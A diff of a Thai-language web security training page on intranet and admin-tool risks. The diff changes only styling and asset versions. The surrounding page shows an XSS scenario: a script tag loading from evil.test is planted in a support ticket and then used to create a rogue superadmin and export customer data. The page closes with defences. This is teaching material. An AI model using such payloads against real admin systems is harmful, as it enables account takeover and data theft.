@@ -9,8 +9,8 @@
 <link rel="icon" href="../favicon.svg" type="image/svg+xml">
 <link rel="apple-touch-icon" href="../apple-touch-icon.png">
 <link rel="manifest" href="../site.webmanifest">
-<meta name="theme-color" content="#000000">
-<link rel="stylesheet" href="../assets/site.css?v=9ae1fedbc4">
+<meta name="theme-color" content="#f6f5f1">
+<link rel="stylesheet" href="../assets/site.css?v=84b7be09b0">
 <script src="../assets/consent.js?v=9320b4a322"></script>
 </head>
 <body data-slug="18-intranet-and-admin">
@@ -59,17 +59,17 @@
 <p class="prompt">guest@websec ~ % <b>man 18-intranet-and-admin</b></p>
 <h1>18 · ความปลอดภัยของ intranet และระบบ admin</h1>
 <p class="lede">เครื่องมือ admin มีอำนาจมากที่สุด สร้างเร็วที่สุด และถูกตรวจน้อยที่สุด ผู้โจมตีรู้ดี ยึด admin ได้คนเดียวก็ได้ผู้ใช้ทุกคน</p>
-<h2>ทำไมระบบ admin จึงพิเศษ</h2>
+<h2 class="h-danger">ทำไมระบบ admin จึงพิเศษ</h2>
 <p>หน้า admin ทำได้ทุกอย่าง และแสดงสิ่งที่คนทั่วไปพิมพ์เข้ามา: ticket โปรไฟล์ ชื่อไฟล์ เหมาะกับ XSS มาก</p>
 <p>"ระบบภายใน" ไม่ใช่กำแพง เบราว์เซอร์ของพนักงานก็ใช้อ่านอีเมลและท่องเว็บด้วย</p>
-<h2>18.1 Cross-site scripting ในเครื่องมือ admin</h2>
+<h2 class="h-danger">18.1 Cross-site scripting ในเครื่องมือ admin</h2>
 <p>ฟิลด์ที่ไม่ได้ escape ช่องเดียวในหน้า admin ก็พอ สคริปต์รันในนาม admin และแอบสร้าง admin ใหม่ได้</p>
 <div class="anim" data-actors="Attacker|Public site|Admin app|Support agent" data-title="จาก ticket ซัพพอร์ต สู่การยึดระบบทั้งหมด"><script type="application/json">[{"f": 0, "t": 1, "l": "ticket subject: Refund <script src=//evil.test/a.js>", "k": "a", "c": "เว็บสาธารณะ escape อย่างถูกต้อง จึงไม่มีอะไรเกิดขึ้นที่นั่น"}, {"f": 3, "t": 2, "l": "GET /admin/tickets", "c": "พนักงานซัพพอร์ตเปิดคิว ticket ในเครื่องมือ admin ภายใน"}, {"f": 2, "t": 3, "l": "<td><%= raw ticket.subject %><\/td>", "k": "a", "c": "view ของ admin ถูกสร้างอย่างเร่งรีบ และแสดงหัวเรื่องโดยไม่ escape"}, {"n": 3, "l": "a.js runs with the agent's session", "k": "a", "c": "สคริปต์รันบน <code>admin.example.com<\/code> และอ่าน CSRF token จากหน้าได้ token จึงไม่ช่วย"}, {"f": 3, "t": 2, "l": "POST /admin/users {role: superadmin, email: backup@evil.test}", "k": "a", "c": "มันสร้าง superadmin คนใหม่อย่างเงียบๆ"}, {"f": 0, "t": 2, "l": "log in as backup@evil.test → export all customers", "k": "a", "c": "<b>ระบบถูกยึดทั้งหมด<\/b> audit log ชี้ว่าเป็นความผิดของพนักงานซัพพอร์ต"}, {"n": 2, "l": "escaped views + CSP + re-auth for role changes + alert on new admins", "k": "k", "c": "ข้อใดข้อหนึ่งก็ตัดห่วงโซ่นี้ได้ การ escape คือทางแก้จริง ที่เหลือช่วยจำกัดความเสียหาย"}]</script></div>
 <p>ทางแก้เดียวกับหัวข้อ 04 แต่ต้องใช้กับเครื่องมือภายใน <b>เข้มงวดเท่ากัน</b></p>
-<h2>18.2 CSRF ต่อผู้ดูแลระบบ</h2>
+<h2 class="h-danger">18.2 CSRF ต่อผู้ดูแลระบบ</h2>
 <p>CSRF ต่อ admin ทำได้ทุกอย่างที่ admin ทำได้ ตัวอย่างจริง: หน้าเว็บที่แอบเปลี่ยนการตั้งค่าเราเตอร์ที่บ้านของคนอื่น</p>
 <p>ป้องกันแบบเดียวกับหัวข้อ 07 อย่าปิด CSRF "เพราะเป็นของภายใน"</p>
-<h2>18.3 ข้อควรระวังเพิ่มเติม</h2>
+<h2 class="h-fix">18.3 ข้อควรระวังเพิ่มเติม</h2>
 <p>วางแผนสำหรับวันที่บัญชี admin ถูกยึด:</p>
 <div class="demo"><header><b>sim: เสริมความแข็งแรงให้ระบบ admin</b><span>ผู้โจมตีได้ session ของพนักงานซัพพอร์ต จะไปได้ไกลแค่ไหน?</span></header><div class="body">
 <div class="grid2">
@@ -129,7 +129,7 @@ app.use(vhost("admin.example.com", admin));            <span class="c">// separa
   </main>
   <footer class="site">อ้างอิงจาก <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> และ <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla Web Security Guidelines</a> เขียนสำหรับทีมพัฒนาของเรา ตัวอย่างโค้ดเพื่อการอธิบาย ข้อความในผลการจำลองบางส่วนยังเป็นภาษาอังกฤษ</footer>
 </div>
-<script src="../assets/site.js?v=3825cbbd72"></script>
+<script src="../assets/site.js?v=534952a2d5"></script>
 <script>
 
 const opts = [
